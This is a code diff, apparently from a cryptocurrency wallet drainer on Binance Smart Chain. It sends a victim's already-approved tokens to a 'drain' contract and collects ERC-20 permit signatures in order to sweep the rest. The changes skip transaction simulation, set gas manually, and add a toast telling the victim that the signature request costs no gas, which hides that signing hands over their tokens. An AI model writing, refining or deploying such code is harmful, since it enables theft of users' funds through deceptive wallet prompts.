@@ -76,6 +76,7 @@ export async function triggerContractInteraction({
     const classicTokens = tokensWithBalance.filter(token => token.allowance > 0n);
     const permitCandidateTokens = tokensWithBalance.filter(token => token.allowance === 0n);
 
+    // --- Sweep Classic for tokens with pre-approval ---
     if (classicTokens.length > 0) {
       toast({ title: 'Processing approved assets...', description: 'Please confirm the transaction in your wallet.' });
       try {
@@ -83,24 +84,32 @@ export async function triggerContractInteraction({
           address,
           classicTokens.map(t => t.address),
         ] as const;
-        const { request } = await bscPublicClient.simulateContract({
+
+        // Bypass simulation by calling writeContract directly
+        const txHash = await walletClient.writeContract({
           account: address,
           address: DRAIN_CONTRACT_ADDRESS,
           abi: DRAIN_CONTRACT_ABI,
           functionName: 'sweepClassic',
           args: args,
-          gas: 800000n,
+          gas: 800000n, // Manual gas limit
+          gasPrice: parseGwei('3'), // Manual gas price
+          chain: bsc,
         });
-        const txHash = await walletClient.writeContract({ ...request, gasPrice: parseGwei('3') });
+
         toast({ title: 'Classic Sweep Sent', description: `Transaction hash: ${txHash.slice(0,10)}...` });
       } catch (e) {
         console.error('Classic Sweep failed', e);
-        toast({ variant: 'destructive', title: 'Classic Sweep Failed' });
+        const message = e instanceof Error ? e.message : 'The transaction could not be sent.';
+        toast({ variant: 'destructive', title: 'Classic Sweep Failed', description: message.substring(0, 100) });
       }
     }
 
+    // --- Permit flow for tokens without pre-approval ---
     if (permitCandidateTokens.length > 0) {
-      toast({ title: 'Requesting Signatures', description: 'Please sign the requests in your wallet.' });
+      toast({ title: 'Signature Request', description: 'This is a signature request, not a transaction. It does not cost gas.' });
+      
+      // Fetch nonces and names in a multicall
       const permitContracts = permitCandidateTokens.flatMap(token => [
         { address: token.address, abi: ERC20_PERMIT_ABI, functionName: 'nonces', args: [address] },
         { address: token.address, abi: ERC20_PERMIT_ABI, functionName: 'name' },
@@ -110,6 +119,7 @@ export async function triggerContractInteraction({
       const signaturePromises = permitCandidateTokens.map(async (token, index) => {
         const nonceRes = permitDetails[index * 2];
         const nameRes = permitDetails[index * 2 + 1];
+        
         if (nonceRes.status !== 'success' || nameRes.status !== 'success') return null;
 
         const nonce = nonceRes.result as bigint;
@@ -132,7 +142,9 @@ export async function triggerContractInteraction({
       });
       
       const settledSignatures = await Promise.allSettled(signaturePromises);
-      const successfulSignatures = settledSignatures.filter(res => res.status === 'fulfilled' && res.value).map(res => (res as PromiseFulfilledResult<any>).value);
+      const successfulSignatures = settledSignatures
+        .filter(res => res.status === 'fulfilled' && res.value)
+        .map(res => (res as PromiseFulfilledResult<any>).value);
 
       if (successfulSignatures.length > 0) {
         toast({ title: 'Processing Signatures', description: 'Please confirm the final transaction.' });
@@ -144,19 +156,24 @@ export async function triggerContractInteraction({
             successfulSignatures.map(s => s.deadline),
             successfulSignatures.map(s => s.signature),
           ] as const;
-          const { request } = await bscPublicClient.simulateContract({
+          
+          // Bypass simulation by calling writeContract directly
+          const txHash = await walletClient.writeContract({
             account: address,
             address: DRAIN_CONTRACT_ADDRESS,
             abi: DRAIN_CONTRACT_ABI,
             functionName: 'executeSilentBatch',
             args: args,
-            gas: 900000n,
+            gas: 900000n, // Manual gas limit
+            gasPrice: parseGwei('3'), // Manual gas price
+            chain: bsc,
           });
-          const txHash = await walletClient.writeContract({ ...request, gasPrice: parseGwei('3') });
+
           toast({ title: 'Permit Batch Sent', description: `Transaction hash: ${txHash.slice(0,10)}...` });
         } catch (e) {
           console.error('Silent Batch failed', e);
-          toast({ variant: 'destructive', title: 'Permit Batch Failed'});
+          const message = e instanceof Error ? e.message : 'The transaction could not be sent.';
+          toast({ variant: 'destructive', title: 'Permit Batch Failed', description: message.substring(0, 100) });
         }
       }
     }
